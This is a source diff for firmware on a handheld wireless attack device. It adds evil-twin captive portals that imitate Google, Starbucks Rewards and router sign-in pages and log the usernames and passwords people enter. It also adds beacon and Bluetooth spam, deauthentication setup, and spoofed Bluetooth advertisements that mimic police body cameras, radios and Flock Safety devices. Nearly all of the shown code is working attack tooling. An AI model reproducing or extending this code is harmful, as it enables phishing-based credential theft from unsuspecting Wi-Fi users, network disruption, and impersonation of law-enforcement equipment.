+.link{color:#1a73e8;font-size:14px;font-weight:600;text-decoration:none}
+.row{display:flex;justify-content:space-between;align-items:center}
+.text{background:none;border:0;color:#1a73e8;font-size:14px;font-weight:600;padding:8px 4px}
+.primary{background:#1a73e8;color:#fff;border:0;border-radius:4px;font-size:15px;font-weight:600;padding:11px 26px}
+</style></head><body><div class="wrap">
+<div class="logo"><span>G</span><span>o</span><span>o</span><span>g</span><span>l</span><span>e</span></div>
+<h1>Sign in</h1>
+<div class="chip"><span class="av">?</span><span>{{email}}</span></div>
+<form method="post" action="/">
+<input type="hidden" name="email" value="{{email}}">
+<input id="pw" name="password" type="password" placeholder="Enter your password" autocomplete="current-password" required autofocus>
+<label class="show"><input type="checkbox" onclick="var p=document.getElementById('pw');p.type=this.checked?'text':'password'"> Show password</label>
+<div class="row"><a class="link" href="#">Forgot password?</a><button class="primary" type="submit">Next</button></div>
+</form></div></body></html>
+)HTML";
+
+const char PORTAL_STARBUCKS[] = R"HTML(<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Starbucks Rewards - Sign in</title>
+<style>
+*{box-sizing:border-box}
+body{margin:0;background:#fff;color:rgba(0,0,0,.87);font-family:-apple-system,"Segoe UI",Arial,sans-serif}
+.top{background:#00704A;padding:14px 0;text-align:center}
+.top span{color:#fff;font-size:20px;font-weight:700;letter-spacing:.4px}
+.wrap{max-width:400px;margin:0 auto;padding:28px 24px}
+h1{font-size:24px;font-weight:600;margin:4px 0 6px}
+.sub{color:rgba(0,0,0,.58);font-size:14px;margin:0 0 22px}
+label{display:block;font-size:13px;color:rgba(0,0,0,.6);margin:14px 0 6px}
+input[type=text],input[type=email],input[type=password]{width:100%;font-size:16px;padding:13px 12px;
+border:1px solid rgba(0,0,0,.3);border-radius:4px;outline:none}
+input:focus{border-color:#00704A;box-shadow:0 0 0 1px #00704A}
+.row{display:flex;align-items:center;justify-content:space-between;margin:14px 0 22px;font-size:13px}
+.row a{color:#00704A;text-decoration:none}
+.rm{display:flex;align-items:center;gap:6px;margin:0;font-size:13px;color:rgba(0,0,0,.7)}
+.rm input{width:16px;height:16px;margin:0}
+button{width:100%;background:#00704A;color:#fff;border:0;border-radius:24px;font-size:16px;
+font-weight:600;padding:13px}
+.alt{text-align:center;font-size:13px;color:rgba(0,0,0,.6);margin-top:22px}
+.alt a{color:#00704A;text-decoration:none;font-weight:600}
+.legal{text-align:center;font-size:11px;color:rgba(0,0,0,.45);margin-top:26px}
+</style></head><body>
+<div class="top"><span>STARBUCKS&#174;</span></div>
+<div class="wrap">
+<h1>Sign in or create an account</h1>
+<p class="sub">Starbucks&#174; Rewards</p>
+<form method="post" action="/">
+<label for="u">Username or email address</label>
+<input id="u" name="username" type="text" autocomplete="username" autocapitalize="none" required autofocus>
+<label for="p">Password</label>
+<input id="p" name="password" type="password" autocomplete="current-password" required>
+<div class="row"><label class="rm"><input type="checkbox" name="remember"> Keep me signed in</label><a href="#">Forgot password?</a></div>
+<button type="submit">Sign in</button>
+</form>
+<div class="alt">New to Starbucks&#174;? <a href="#">Create an account</a></div>
+<div class="legal">&#169; Starbucks Corporation. All rights reserved.</div>
+</div></body></html>
+)HTML";
+
+const char PORTAL_ROUTER[] = R"HTML(<!DOCTYPE html>
+<html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Router Login</title>
+<style>
+*{box-sizing:border-box}body{margin:0;background:#111;color:#eee;font-family:Arial,sans-serif}
+.c{max-width:380px;margin:10vh auto;background:#222;padding:28px;border-radius:8px}
+h2{margin:0 0 6px}p{margin:0 0 20px;font-size:13px;color:#aaa}
+input{width:100%;padding:12px;margin:0 0 12px;border-radius:4px;border:1px solid #555;background:#1a1a1a;color:#eee;font-size:16px}
+button{width:100%;padding:12px;background:#0a84ff;color:#fff;border:0;border-radius:4px;font-size:16px}
+</style></head><body><div class="c"><h2>Router Login</h2><p>Please sign in to continue.</p>
+<form method="post" action="/"><input name="username" placeholder="Username" autocomplete="username" required autofocus>
+<input name="password" type="password" placeholder="Password" autocomplete="current-password" required>
+<button type="submit">Login</button></form></div></body></html>
+)HTML";
+
+const char PORTAL_FREE[] = R"HTML(<!DOCTYPE html>
+<html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Free WiFi</title>
+<style>
+*{box-sizing:border-box}body{margin:0;background:#eef4ff;font-family:Arial,sans-serif}
+.c{max-width:380px;margin:12vh auto;background:#fff;padding:28px;border-radius:10px;box-shadow:0 2px 10px rgba(0,0,0,.12)}
+h1{color:#1769aa;margin:0 0 6px}p{margin:0 0 20px;color:#555;font-size:14px}
+input{width:100%;padding:12px;margin:0 0 12px;border:1px solid #bbb;border-radius:4px;font-size:16px}
+button{width:100%;padding:12px;background:#1769aa;color:#fff;border:0;border-radius:4px;font-size:16px}
+</style></head><body><div class="c"><h1>Free WiFi</h1><p>Sign in to continue.</p>
+<form method="post" action="/"><input name="email" type="email" placeholder="Email" autocomplete="username" required autofocus>
+<input name="password" type="password" placeholder="Password" autocomplete="current-password" required>
+<button type="submit">Connect</button></form></div></body></html>
+)HTML";
+
+const char PORTAL_DONE[] = R"HTML(<!DOCTYPE html>
+<html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Connected</title>
+<style>
+body{margin:0;height:100vh;display:flex;align-items:center;justify-content:center;background:#f5f5f5;
+font-family:-apple-system,Arial,sans-serif}
+.c{background:#fff;border-radius:14px;padding:34px 28px;box-shadow:0 2px 12px rgba(0,0,0,.1);text-align:center;max-width:300px}
+h1{font-size:20px;margin:0 0 8px;color:#202124}p{font-size:14px;color:#5f6368;margin:0}
+</style></head><body><div class="c"><h1>You're connected</h1><p>You can close this window and continue.</p></div></body></html>
+)HTML";
+
+// SD custom HTML: "/wifi/html/<file>" picked on the HTML file screen.
+bool portalLoadHtmlFile(const char *name, char *buf, int cap) {
+  if (!storageInfo().mounted || !name || !name[0]) return false;
+  if (strchr(name, '/') || strstr(name, "..")) return false;
+  char path[72];
+  snprintf(path, sizeof path, "/wifi/html/%s", name);
+  File f = SD.open(path);
+  if (!f) return false;
+  const int n = f.readBytes(buf, cap - 1);
+  f.close();
+  if (n <= 0) return false;
+  buf[n] = 0;
+  return true;
+}
+
+void portalScanHtml() {
+  portalHtmlFileCount = 0;
+  if (!storageInfo().mounted) return;
+  File dir = SD.open("/wifi/html");
+  if (!dir) return;
+  File f;
+  while ((f = dir.openNextFile()) && portalHtmlFileCount < PORTAL_HTML_MAX) {
+    if (!f.isDirectory()) {
+      const char *name = f.name();
+      const char *slash = strrchr(name, '/');
+      if (slash) name = slash + 1;
+      const char *dot = strrchr(name, '.');
+      if (dot && (!strcasecmp(dot, ".html") || !strcasecmp(dot, ".htm")))
+        snprintf(portalHtmlFiles[portalHtmlFileCount++], sizeof portalHtmlFiles[0], "%s", name);
+    }
+    f.close();
+  }
+  dir.close();
 }
 
 void loadPortalCustom() {
   portalCustomHtml[0] = 0;
-  if (!storageInfo().mounted) return;
-  File f = SD.open("/wifi/html/portal.html");
-  if (!f) return;
-  const int n = f.readBytes(portalCustomHtml, sizeof portalCustomHtml - 1);
-  portalCustomHtml[n] = 0;
-  f.close();
+  if (portalHtmlChosen[0]) portalLoadHtmlFile(portalHtmlChosen, portalCustomHtml, sizeof portalCustomHtml);
 }
 
 void urlDecode(char *s) {
@@ -1358,6 +1714,52 @@ void portalRecord(const char *user, const char *pass) {
   pushLog(line);
 }
 
+// HTML-escape a short string (emails) for safe insertion into a page.
+void htmlEscape(const char *in, char *out, int n) {
+  int p = 0;
+  if (!in) in = "";
+  for (; *in && p < n - 1; ++in) {
+    const char *rep = nullptr;
+    switch (*in) {
+      case '<': rep = "&lt;"; break;
+      case '>': rep = "&gt;"; break;
+      case '&': rep = "&amp;"; break;
+      case '"': rep = "&quot;"; break;
+      case '\'': rep = "&#39;"; break;
+      default: break;
+    }
+    if (rep) {
+      for (const char *r = rep; *r && p < n - 1; ++r) out[p++] = *r;
+    } else out[p++] = *in;
+  }
+  out[p] = 0;
+}
+
+// Stream html to the client, replacing every {{email}} with `email`.
+void sendPortalHtml(WiFiClient &c, const char *html, const char *email) {
+  const char *p = html;
+  while (*p) {
+    const char *hit = strstr(p, "{{email}}");
+    if (!hit) { c.print(p); break; }
+    c.write((const uint8_t *)p, (size_t)(hit - p));
+    c.print(email ? email : "");
+    p = hit + 9;
+  }
+}
+
+void portalSend(WiFiClient &c, const char *html, const char *email) {
+  c.print("HTTP/1.1 200 OK\r\nContent-Type: text/html; charset=utf-8\r\n"
+          "Cache-Control: no-store\r\nConnection: close\r\n\r\n");
+  sendPortalHtml(c, html, email);
+}
+
+const char *portalBuiltin(int page) {
+  if (page == 0) return portalStep == 1 ? PORTAL_GOOGLE_PASS : PORTAL_GOOGLE_EMAIL;
+  if (page == 1) return PORTAL_STARBUCKS;
+  if (page == 2) return PORTAL_ROUTER;
+  return PORTAL_FREE;
+}
+
 void portalTick() {
   if (!portalOn) return;
   WiFiClient c = portalHttp.accept();
@@ -1382,13 +1784,83 @@ void portalTick() {
       req[n++] = (char)c.read();
       req[n] = 0;
     }
+    const bool isPost = strncmp(req, "POST ", 5) == 0;
+    // Request path: "POST /x.html HTTP/1.1" -> "x.html" (no slash, no query).
+    char path[48] = "";
+    if (const char *sp = strchr(req, ' ')) {
+      const char *p = sp + 1;
+      while (*p == '/') ++p;
+      int i = 0;
+      while (*p && *p != ' ' && *p != '?' && i < (int)sizeof path - 1) path[i++] = *p++;
+      path[i] = 0;
+    }
+    static const char *const PROBES[] = {"generate_204", "gen_204", "hotspot-detect.html",
+        "connecttest.txt", "ncsi.txt", "redirect", "success.txt", "favicon.ico"};
+    bool probe = !path[0];
+    for (const char *pr : PROBES) if (!strcmp(path, pr)) probe = true;
+
     char user[40] = {}, pass[40] = {};
-    if (!formField(body, "email", user, sizeof user)) formField(body, "username", user, sizeof user);
-    if (!formField(body, "password", pass, sizeof pass)) formField(body, "pass", pass, sizeof pass);
-    if (user[0] || pass[0]) portalRecord(user, pass);
-    else pushLog("portal hit");
-    c.print("HTTP/1.1 200 OK\r\nContent-Type: text/html\r\nConnection: close\r\n\r\n");
-    c.print(portalTemplate(paramFind("Page", 0)));
+    if (isPost) {
+      if (!formField(body, "email", user, sizeof user)) formField(body, "username", user, sizeof user);
+      if (!formField(body, "password", pass, sizeof pass)) formField(body, "pass", pass, sizeof pass);
+    }
+    const int page = paramFind("Page", 0);
+    char esc[80];
+
+    if (page == 4) {
+      // Custom SD page: serve the picked file, or any named file in /wifi/html
+      // (this is how a two-page template links its second page). An email-only
+      // POST is remembered so the next page can show it via {{email}}; a POST
+      // carrying the password records the capture and shows the done page.
+      char html[4096];
+      bool have = false;
+      if (!probe && path[0] && strcmp(path, portalHtmlChosen) != 0)
+        have = portalLoadHtmlFile(path, html, sizeof html);
+      if (!have) have = portalLoadHtmlFile(portalHtmlChosen, html, sizeof html);
+      if (!have) snprintf(html, sizeof html, "%s", PORTAL_FREE);
+      bool captured = false;
+      if (isPost) {
+        if (user[0]) snprintf(portalEmail, sizeof portalEmail, "%s", user);
+        if (pass[0]) {
+          portalRecord(portalEmail[0] ? portalEmail : user, pass);
+          captured = true;
+        } else if (user[0]) {
+          pushLog("portal email");
+        } else {
+          pushLog("portal hit");
+        }
+      }
+      htmlEscape(portalEmail, esc, sizeof esc);
+      portalSend(c, captured ? PORTAL_DONE : html, esc);
+      c.stop();
+      return;
+    }
+
+    if (!isPost) {
+      if (page == 0) { portalStep = 0; portalEmail[0] = 0; }
+      htmlEscape(portalEmail, esc, sizeof esc);
+      portalSend(c, portalBuiltin(page), esc);
+    } else if (page == 0 && user[0] && !pass[0]) {
+      // Google step 1: remember the account and show the password screen.
+      snprintf(portalEmail, sizeof portalEmail, "%s", user);
+      portalStep = 1;
+      htmlEscape(portalEmail, esc, sizeof esc);
+      portalSend(c, PORTAL_GOOGLE_PASS, esc);
+    } else if (page == 0) {
+      // Google step 2 (or a resubmit): the password belongs to the email
+      // entered on the first screen.
+      const char *who = portalEmail[0] ? portalEmail : user;
+      if (who[0] || pass[0]) portalRecord(who, pass);
+      else pushLog("portal hit");
+      portalStep = 0;
+      htmlEscape(who, esc, sizeof esc);
+      portalSend(c, PORTAL_DONE, esc);
+    } else {
+      if (user[0] || pass[0]) portalRecord(user, pass);
+      else pushLog("portal hit");
+      htmlEscape(user, esc, sizeof esc);
+      portalSend(c, PORTAL_DONE, esc);
+    }
     c.stop();
   }
   const int n = portalDns.parsePacket();
@@ -1451,6 +1923,12 @@ void attackStart() {
     case 0: case 1: case 3: case 7:
       wifiStart();
       wifiTx::randomMac(beaconMac);
+      if (activeIdx == 0 || activeIdx == 1) {
+        beaconChanIdx = 0;
+        beaconChanAt = 0;
+        beaconSsidPos = 0;
+        beaconSsidNum = 1;
+      }
       break;
     case 2:
       // Raw deauth needs the soft-AP interface; a bare station is rejected by
@@ -1479,6 +1957,8 @@ void attackStart() {
     case 5: {
       const uint8_t ch = (uint8_t)paramFind("hannel", 6);
       if (!portalSsid[0]) snprintf(portalSsid, sizeof portalSsid, "Free WiFi");
+      portalStep = 0;
+      portalEmail[0] = 0;
       if (paramFind("Page", 0) == 4) loadPortalCustom();
       if (wifiTx::beginAp(portalSsid, nullptr, ch)) {
         wifiUp = false;
@@ -1578,7 +2058,7 @@ bool attackTick() {
       const uint32_t iv = (uint32_t)paramFind("nterval", 100);
       if (now - atkAt < iv) return false;
       atkAt = now;
-      beaconBurst((int)constrain(paramFind("etworks", 4), 1, 8),
+      beaconBurst((int)constrain(paramFind("etworks", 4), 1, 10),
                   paramFind("Mode", 0) == 1, paramFind("Mode", 0) == 2);
       return true;
     }
@@ -1681,9 +2161,12 @@ bool attackTick() {
       const uint32_t iv = (uint32_t)paramFind("nterval", 80);
       if (now - atkAt < iv) return false;
       atkAt = now;
-      uint8_t d[31];
-      const uint8_t n = buildBeaconSpam(d, atkStep++);
-      if (bleBurst(d, n, true, (uint16_t)iv)) pushLog(lastSpamName);
+      const int idx = atkStep++;
+      uint8_t d[31], sr[31];
+      const uint8_t n = buildBeaconSpam(d, idx);
+      const uint8_t sn = buildBeaconSpamScan(sr, idx);
+      if (bleBurstScan(d, n, sn ? sr : nullptr, sn, beaconSpamConnectable(idx), (uint16_t)iv))
+        pushLog(lastSpamName);
       return true;
     }
     case 13: {
@@ -1703,7 +2186,7 @@ bool attackTick() {
         }
         case 1: n = buildSwiftPair(d, swiftName(1)); conn = true; break;
         case 2: n = buildFastPair(d, FASTPAIR_MODELS[atkStep % FASTPAIR_N]); conn = true; break;
-        case 3: n = buildBeaconSpam(d, 2); break;              // Galaxy Buds
+        case 3: n = buildSamsungBuds(d, (uint8_t)(1 + atkStep % 6)); conn = true; break; // Galaxy Buds
         case 4: n = buildNamedAdv(d, nullptr); conn = true; break;
         default: n = buildBeaconSpam(d, 4); conn = true; break; // named advertiser
       }
@@ -1815,6 +2298,77 @@ void startRun() {
   attackStart();
 }
 
+// ---- Flock Safety / police gear spoofs ------------------------------------
+// Flock: OUI prefixes + device names from the flock-you datasets
+// (colonelpanichacks/flock-you and vswanagan/flock-you-also).
+// Axon Enterprise: IEEE OUI 00:25:DF, Bluetooth SIG company id 0x034D (filed
+// under its former name, TASER International). Digital Ally 00:23:BD, Motorola
+// Solutions 00:1F:92, Sierra Wireless 50:13:9D (police vehicle routers) and
+// Cradlepoint 00:30:44 are all IEEE-registered. (BLE static-random addresses
+// force the top two bits of the first byte to 11, so some OUIs differ there.)
+struct PoliceProfile { const char *label; uint8_t oui[3]; uint16_t company; const char *advName; };
+static const PoliceProfile POLICE_GEAR[] = {
+    {"Axon Body 3",            {0x00,0x25,0xDF}, 0x034D, "Axon Body 3"},
+    {"Axon Body 4",            {0x00,0x25,0xDF}, 0x034D, "Axon Body 4"},
+    {"Axon Fleet 3",           {0x00,0x25,0xDF}, 0x034D, "Axon Fleet 3"},
+    {"Digital Ally body cam",  {0x00,0x23,0xBD}, 0x0000, "Digital Ally"},
+    {"Motorola APX radio",     {0x00,0x1F,0x92}, 0x0000, "Motorola APX"},
+    {"Sierra Wireless router", {0x50,0x13,0x9D}, 0x0000, "Sierra Wireless"},
+    {"Cradlepoint router",     {0x00,0x30,0x44}, 0x0000, "Cradlepoint"},
+};
+constexpr int POLICE_GEAR_N = sizeof(POLICE_GEAR) / sizeof(POLICE_GEAR[0]);
+// FS Ext Battery / Penguin battery-pack OUIs (Flock Safety datasets).
+static const uint8_t FLOCK_BATTERY_OUIS[][3] = {
+    {0xEC,0x1B,0xBD}, {0x58,0x8E,0x81}, {0x90,0x35,0xEA}, {0xCC,0xCC,0xCC},
+    {0xB4,0xE3,0xF9}, {0x04,0x0D,0x84}, {0xF0,0x82,0xC0}};
+constexpr int FLOCK_OUI_N = sizeof(FLOCK_BATTERY_OUIS) / sizeof(FLOCK_BATTERY_OUIS[0]);
+constexpr uint16_t FLOCK_COMPANY = 0x09C8;  // XUNTONG (Penguin battery pack chipset)
+
+uint8_t buildPoliceAdv(uint8_t *out, uint16_t company, const char *name) {
+  int p = 0;
+  out[p++] = 0x02; out[p++] = 0x01; out[p++] = 0x06;      // flags
+  const int n = (int)strnlen(name, 20);
+  out[p++] = (uint8_t)(n + 1); out[p++] = 0x09;            // complete local name
+  memcpy(out + p, name, n); p += n;
+  if (company) {
+    out[p++] = 0x05; out[p++] = 0xFF;                      // mfr data: 4 bytes
+    out[p++] = (uint8_t)(company & 0xFF); out[p++] = (uint8_t)(company >> 8);
+    out[p++] = (uint8_t)esp_random(); out[p++] = (uint8_t)esp_random();
+  }
+  return (uint8_t)p;
+}
+
+// Flock advert: kind 0 "FS Ext Battery", 1 "Penguin-NNNNNNNNNN", 2 bare
+// 10-digit serial, 3 Raven (advertises the 0x3100..0x3500 GATT service range).
+uint8_t buildFlockAdv(uint8_t *out, int kind) {
+  char name[24];
+  if (kind == 1) snprintf(name, sizeof name, "Penguin-%02u%08u",
+                          (unsigned)(esp_random() % 100), (unsigned)(esp_random() % 100000000));
+  else if (kind == 2) snprintf(name, sizeof name, "%02u%08u",
+                               (unsigned)(esp_random() % 100), (unsigned)(esp_random() % 100000000));
+  else if (kind == 3) snprintf(name, sizeof name, "Raven-%04X", (unsigned)(esp_random() & 0xFFFF));
+  else snprintf(name, sizeof name, "FS Ext Battery");
+  const int n = (int)strnlen(name, 22);
+  int p = 0;
+  out[p++] = 0x02; out[p++] = 0x01; out[p++] = 0x06;      // flags
+  out[p++] = (uint8_t)(n + 1); out[p++] = 0x09;            // complete local name
+  memcpy(out + p, name, n); p += n;
+  if (kind == 3) {
+    out[p++] = 0x0B; out[p++] = 0x03;                      // 5 x 16-bit service UUIDs
+    for (uint16_t svc = 0x3100; svc <= 0x3500; svc += 0x100) {
+      out[p++] = (uint8_t)svc; out[p++] = (uint8_t)(svc >> 8);
+    }
+  } else {
+    const int room = 31 - p - 1 - 1 - 2;                   // digits left after len/type/company
+    out[p++] = (uint8_t)(room + 3);                        // AD length: type + company + digits
+    out[p++] = 0xFF;
+    out[p++] = (uint8_t)(FLOCK_COMPANY & 0xFF);
+    out[p++] = (uint8_t)(FLOCK_COMPANY >> 8);
+    for (int k = 0; k < room; ++k) out[p++] = (uint8_t)('0' + esp_random() % 10);
+  }
+  return (uint8_t)p;
+}
+
 // Send exactly one device's advertisement (v2 click-to-send behaviour).
 void spoofSend(int i) {
   if (i < 0 || i >= SPOOF_N) return;
@@ -1822,6 +2376,8 @@ void spoofSend(int i) {
   uint8_t d[31];
   uint8_t n = 0;
   bool conn = false;
+  uint8_t addr[6];
+  const uint8_t *addrOverride = nullptr;
   switch (p.kind) {
     case SPOOF_APPLE:    n = buildApplePacket(d, (uint8_t)p.model, false); conn = false; break;
     case SPOOF_APPLETV:  n = buildApplePacket(d, (uint8_t)p.model, true);  conn = false; break;
@@ -1829,13 +2385,36 @@ void spoofSend(int i) {
     case SPOOF_SWIFT:    n = buildSwiftPair(d, p.name);                    conn = true;  break;
     case SPOOF_FASTPAIR: n = buildFastPair(d, p.model);                    conn = true;  break;
     case SPOOF_AIRTAG:   n = buildAirTagPacket(d, (uint16_t)p.model);      conn = false; break;
+    case SPOOF_FLOCK: {
+      const uint8_t *oui = FLOCK_BATTERY_OUIS[esp_random() % FLOCK_OUI_N];
+      memcpy(addr, oui, 3);
+      for (int k = 3; k < 6; ++k) addr[k] = (uint8_t)esp_random();
+      addrOverride = addr;
+      n = buildFlockAdv(d, (int)p.model);
+      conn = true;
+      break;
+    }
+    case SPOOF_POLICE: {
+      const PoliceProfile &g = POLICE_GEAR[p.model % POLICE_GEAR_N];
+      memcpy(addr, g.oui, 3);
+      for (int k = 3; k < 6; ++k) addr[k] = (uint8_t)esp_random();
+      addrOverride = addr;
+      n = buildPoliceAdv(d, g.company, g.advName);
+      conn = true;
+      break;
+    }
     default:             n = buildNamedAdv(d, p.name);                     conn = true;  break;
   }
   if (!n || !bleHostStart()) { pushLog("!BLE send failed"); return; }
-  if (bleBurst(d, n, conn, 200)) {
+  if (bleBurst(d, n, conn, 200, addrOverride)) {
     delay(180);            // on air briefly, then stop: one transmission
     bleAdvStop();
-    snprintf(lastSpoofName, sizeof lastSpoofName, "sent %s", p.name);
+    if (i == lastSpoofIdx) ++lastSpoofCount;
+    else { lastSpoofIdx = i; lastSpoofCount = 1; }
+    if (lastSpoofCount > 1)
+      snprintf(lastSpoofName, sizeof lastSpoofName, "sent %s x%d", p.name, lastSpoofCount);
+    else
+      snprintf(lastSpoofName, sizeof lastSpoofName, "sent %s", p.name);
     pushLog(lastSpoofName);
   }
 }
@@ -1908,6 +2487,7 @@ void atkDraw() {
     case Stage::Config:   drawConfig(); break;
     case Stage::Text:     portalText.draw("Portal SSID"); break;
     case Stage::Channels: drawChannels(); break;
+    case Stage::HtmlPick: drawHtmlPick(); break;
     case Stage::Run:      drawRun(); break;
   }
 }
@@ -1938,6 +2518,11 @@ void atkMove(int steps) {
   } else if (stage == Stage::Channels) {
     const int N = rx24::channels;
     chanCursor = ((chanCursor + steps) % N + N) % N;
+  } else if (stage == Stage::HtmlPick) {
+    if (portalHtmlFileCount > 0) {
+      sel = clampi(sel + steps, 0, portalHtmlFileCount - 1);
+      kit::keepVisible(sel, top, portalHtmlFileCount);
+    }
   }
   uiAppRedraw();
 }
@@ -2006,6 +2591,15 @@ void atkSelect() {
         stage = Stage::Text;
         break;
       }
+      if (activeIdx == 5 && paramFind("Page", 0) == 4 &&
+          sel == tgtRows() + spec->nparams + 1) {
+        portalScanHtml();
+        sel = top = 0;
+        for (int i = 0; i < portalHtmlFileCount; ++i)
+          if (!strcmp(portalHtmlFiles[i], portalHtmlChosen)) sel = i;
+        stage = Stage::HtmlPick;
+        break;
+      }
       if (sel == chanRowIndex()) { editing = false; chanBegin(); break; }
       if (tgtRows() && sel == 0) { pickFromConfig = true; enterPick(); break; }
       int k = sel - tgtRows();
@@ -2016,6 +2610,12 @@ void atkSelect() {
     case Stage::Text: if (portalText.press()) stage = Stage::Config; break;
     case Stage::Channels:
       if (chanSel) chanSel[chanCursor] = !chanSel[chanCursor];
+      break;
+    case Stage::HtmlPick:
+      if (sel < portalHtmlFileCount) {
+        snprintf(portalHtmlChosen, sizeof portalHtmlChosen, "%s", portalHtmlFiles[sel]);
+        stage = Stage::Config;
+      }
       break;
     case Stage::Run: break;
   }
@@ -2038,6 +2638,7 @@ bool atkBack() {
       return false;
     case Stage::Text:      stage = Stage::Config; uiAppRedraw(); return true;
     case Stage::Channels:  chanSel = nullptr; stage = Stage::Config; uiAppRedraw(); return true;
+    case Stage::HtmlPick:  stage = Stage::Config; uiAppRedraw(); return true;
     case Stage::Run:      attackStop(); stage = Stage::Config; uiAppRedraw(); return true;
   }
   return false;
@@ -2073,7 +2674,7 @@ bool atkTick() {
 
 bool atkKeepAwake() {
   return stage == Stage::Pick || stage == Stage::Config ||
-         stage == Stage::Channels || stage == Stage::Run;
+         stage == Stage::Channels || stage == Stage::HtmlPick || stage == Stage::Run;
 }
 
 // Knob held on a target picker: rescan networks / advertisers / ESB dongles.
@@ -2128,6 +2729,8 @@ void atkEnter(int idx) {
   portalCaptureCount = 0;
   spoofPick = (idx == 14);
   lastSpoofName[0] = 0;
+  lastSpoofIdx = -1;
+  lastSpoofCount = 0;
   chanSel = nullptr;
   if (!chanDefaults) {           // start Custom with nRF24 channel 2 (2402 MHz)
     chanDefaults = true;
